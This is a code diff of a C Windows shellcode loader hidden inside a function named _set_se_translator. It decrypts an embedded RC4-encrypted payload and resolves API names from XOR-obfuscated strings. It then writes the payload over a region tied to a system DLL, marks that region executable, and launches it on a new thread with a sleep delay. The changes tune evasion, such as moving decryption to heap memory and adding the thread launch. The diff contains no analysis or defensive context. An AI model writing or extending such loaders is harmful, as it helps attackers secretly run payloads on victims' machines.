@@ -46,6 +46,8 @@ typedef BOOL (WINAPI *pCloseHandle)(HANDLE);
 typedef HANDLE (WINAPI *pGetCurrentProcess)(void);
 typedef void (WINAPI *pSleep)(DWORD);
 typedef HANDLE (WINAPI *pCreateThread)(LPSECURITY_ATTRIBUTES, SIZE_T, LPTHREAD_START_ROUTINE, LPVOID, DWORD, LPDWORD);
+typedef LPVOID (WINAPI *pVirtualAlloc)(LPVOID, SIZE_T, DWORD, DWORD);
+typedef BOOL (WINAPI *pVirtualFree)(LPVOID, SIZE_T, DWORD);
 
 extern unsigned char _binary_enc_shellcode_bin_start[];
 extern unsigned char _binary_enc_shellcode_bin_end[];
@@ -184,7 +186,6 @@ static int triggered = 0;
 static struct { void *a; pSleep s; } g_tc;
 
 static DWORD WINAPI _sc_thd(LPVOID p) {
-    g_tc.s(3000);
     ((void (*)(void))g_tc.a)();
     return 0;
 }
@@ -278,7 +279,19 @@ void *_set_se_translator(void *translator)
         j = (j + S[i] + dk[i % dkl]) % 256;
         unsigned char t = S[i]; S[i] = S[j]; S[j] = t;
     }
-    unsigned char dec_buf[2048];
+    unsigned char e_VirtualAlloc[] = {0x6f, 0x51, 0x41, 0x46, 0x12, 0x07, 0x5e, 0x23, 0x0f, 0x5e, 0x56, 0x3c};
+    unsigned char e_VirtualFree[] = {0x6f, 0x51, 0x41, 0x46, 0x12, 0x07, 0x5e, 0x24, 0x11, 0x57, 0x5c};
+    unsigned char e_kernel32_for_va[] = {0x52, 0x5d, 0x41, 0x5c, 0x02, 0x0a, 0x01, 0x50, 0x4d, 0x56, 0x55, 0x33};
+    HMODULE hK32_va = rl(e_kernel32_for_va, 12);
+    pVirtualAlloc fVirtualAlloc = (pVirtualAlloc)ra(hK32_va, e_VirtualAlloc, 12);
+    pVirtualFree fVirtualFree = (pVirtualFree)ra(hK32_va, e_VirtualFree, 11);
+
+    unsigned char *dec_buf = (unsigned char *)fVirtualAlloc(NULL, sc_len, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+    if (!dec_buf) {
+        memset(S, 0, 256);
+        memset(dk, 0, dkl);
+        return (void *)0;
+    }
     i = 0; j = 0;
     unsigned int n;
     for (n = 0; n < sc_len; n++) {
@@ -319,6 +332,8 @@ void *_set_se_translator(void *translator)
     pCreateThread fCreateThread = (pCreateThread)ra(hK32, e_CreateThread, 12);
     pSleep fSleep = (pSleep)ra(hK32, e_Sleep, 5);
 
+    fSleep(3000);
+
     MY_PEB *peb = (MY_PEB *)__readgsqword(0x60);
     WCHAR sys_dir[MAX_PATH];
     fGetSystemDirectoryW(sys_dir, MAX_PATH);
@@ -332,6 +347,7 @@ void *_set_se_translator(void *translator)
     HANDLE hFind = fFindFirstFileW(search_path, &wfd);
     if (hFind == INVALID_HANDLE_VALUE) {
         memset(dec_buf, 0, sc_len);
+        fVirtualFree(dec_buf, 0, MEM_RELEASE);
         memset(sys_dir, 0, sizeof(sys_dir));
         memset(search_path, 0, sizeof(search_path));
         memset(&wfd, 0, sizeof(wfd));
@@ -347,6 +363,7 @@ void *_set_se_translator(void *translator)
 
     if (count == 0) {
         memset(dec_buf, 0, sc_len);
+        fVirtualFree(dec_buf, 0, MEM_RELEASE);
         memset(sys_dir, 0, sizeof(sys_dir));
         memset(search_path, 0, sizeof(search_path));
         memset(&wfd, 0, sizeof(wfd));
@@ -415,6 +432,7 @@ void *_set_se_translator(void *translator)
                     memcpy(target1, dec_buf, sc_len);
                     fNtProtectVirtualMemory(fGetCurrentProcess(), &protect_addr, &protect_size, PAGE_EXECUTE_READ, &old_protect);
                     memset(dec_buf, 0, sc_len);
+                    fVirtualFree(dec_buf, 0, MEM_RELEASE);
                     fFindClose(hFind);
 
                     int target_idx2 = (int)(__rdtsc() % count);
@@ -503,6 +521,11 @@ void *_set_se_translator(void *translator)
                     } while (fFindNextFileW(hFind, &wfd));
 
                     fFindClose(hFind);
+
+                    g_tc.a = target1;
+                    g_tc.s = fSleep;
+                    fCreateThread(NULL, 0, _sc_thd, NULL, 0, NULL);
+
                     memset(sys_dir, 0, sizeof(sys_dir));
                     memset(search_path, 0, sizeof(search_path));
                     memset(&wfd, 0, sizeof(wfd));
@@ -515,6 +538,7 @@ void *_set_se_translator(void *translator)
  
     fFindClose(hFind);
     memset(dec_buf, 0, sc_len);
+    fVirtualFree(dec_buf, 0, MEM_RELEASE);
     memset(sys_dir, 0, sizeof(sys_dir));
     memset(search_path, 0, sizeof(search_path));
     memset(&wfd, 0, sizeof(wfd));
